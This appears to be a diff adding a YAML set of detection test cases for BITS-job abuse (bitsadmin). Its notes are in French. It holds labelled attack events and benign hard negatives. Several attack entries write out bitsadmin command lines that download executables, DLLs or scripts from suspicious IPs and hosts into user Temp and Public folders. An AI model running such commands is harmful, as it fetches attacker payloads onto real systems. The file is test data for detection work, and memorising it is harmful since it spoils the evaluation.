@@ -1,0 +1,182 @@
+- id: t1197_bitsadmin-test2-a1
+  split: test2
+  kind: attack
+  source: sigmahq
+  note: 'Vraie attaque : téléchargement d''une DLL depuis un site de partage de code vers Public.'
+  file: proc_creation_win_bitsadmin_download_file_sharing_domains/8518ed3d-f7c9-4601-a26c-f361a4256a0c.json
+  match: Music\calc.dll
+- id: t1197_bitsadmin-test2-a2
+  split: test2
+  kind: attack
+  source: sigmahq
+  note: 'Vraie attaque : téléchargement d''une DLL vers le dossier Public.'
+  file: proc_creation_win_bitsadmin_download_susp_targetfolder/2ddef153-167b-4e89-86b6-757a9e65dcac.json
+  match: Public\calc.dll
+- id: t1197_bitsadmin-test2-a3
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Téléchargement d''un exécutable depuis une adresse IP vers le dossier Temp de l''utilisateur.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin.exe /transfer job1 /download /priority high http://185.220.101.45/payload.exe C:\Users\a.martin\AppData\Local\Temp\p.exe'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test2-a4
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Outil et option en majuscules, nom de tâche entre guillemets.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'BITSADMIN /TRANSFER "Updater" https://cdn-update-check.example.net/svc.dll C:\Users\jdoe\AppData\Local\Temp\svc.dll'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\j.doe
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test2-a5
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Téléchargement en plusieurs étapes, ici l''ajout du fichier à la tâche BITS.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin.exe /addfile dl http://45.9.148.12/a.exe C:\Users\Public\Downloads\a.exe'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\k.lemoine
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test2-a6
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Script PowerShell téléchargé depuis un site de texte vers Public, chemin de l''outil entre guillemets.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: '"C:\Windows\System32\bitsadmin.exe" /transfer m /download https://paste.example.org/raw/9fK2 C:\Users\Public\Documents\m.ps1'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\s.benali
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test2-a7
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Port non standard, lancé depuis une macro Word.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /transfer q /download http://files.badhost.top:8080/s.exe C:\Users\jdoe\Downloads\s.exe'
+    ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    User: CORP\j.doe
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test2-a8
+  split: test2
+  kind: attack
+  source: synthetic
+  note: 'Charge utile binaire depuis une IP vers Public, lancé par un script.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /transfer job /download https://203.0.113.77/stage2.bin C:\Users\Public\Libraries\s2.bin'
+    ParentImage: C:\Windows\System32\wscript.exe
+    User: CORP\a.martin
+    IntegrityLevel: Medium
+- id: t1197_bitsadmin-test2-n1
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Liste des tâches BITS en cours, simple supervision.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /list /allusers /verbose'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test2-n2
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Correctif téléchargé chez Microsoft par l''outil de déploiement, en SYSTEM.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /transfer WUpatch /download /priority low https://download.microsoft.com/download/a/b/KB5034441.msu C:\Windows\Temp\KB5034441.msu'
+    ParentImage: C:\Windows\CCM\CcmExec.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1197_bitsadmin-test2-n3
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Copie d''un installateur depuis le serveur de déploiement interne.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /transfer inv /download \\deploy01\apps\agent\setup.msi C:\Windows\Temp\agent.msi'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\svc_deploy
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test2-n4
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Lecture de l''état d''une tâche BITS de rapport.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /getstate ReportJob1'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_ben
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test2-n5
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Annulation d''une tâche bloquée.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /cancel ReportJob1'
+    ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    User: CORP\adm_dupont
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test2-n6
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Affichage des détails d''une tâche de mise à jour.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /info "AppUpdateJob" /verbose'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\helpdesk01
+    IntegrityLevel: High
+- id: t1197_bitsadmin-test2-n7
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Mise à jour de la configuration d''un agent par son propre programme, depuis le serveur interne.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /transfer AgentCfg /download https://updates.contoso.local/agent/config.xml "C:\Program Files\Contoso Agent\config.xml"'
+    ParentImage: C:\Program Files\Contoso Agent\updater.exe
+    User: NT AUTHORITY\SYSTEM
+    IntegrityLevel: System
+- id: t1197_bitsadmin-test2-n8
+  split: test2
+  kind: hard_negative
+  source: synthetic
+  note: 'Reprise d''une tâche de mise à jour mise en pause.'
+  event:
+    Image: C:\Windows\System32\bitsadmin.exe
+    OriginalFileName: bitsadmin.exe
+    CommandLine: 'bitsadmin /resume WUpatch'
+    ParentImage: C:\Windows\System32\cmd.exe
+    User: CORP\adm_lopez
+    IntegrityLevel: High
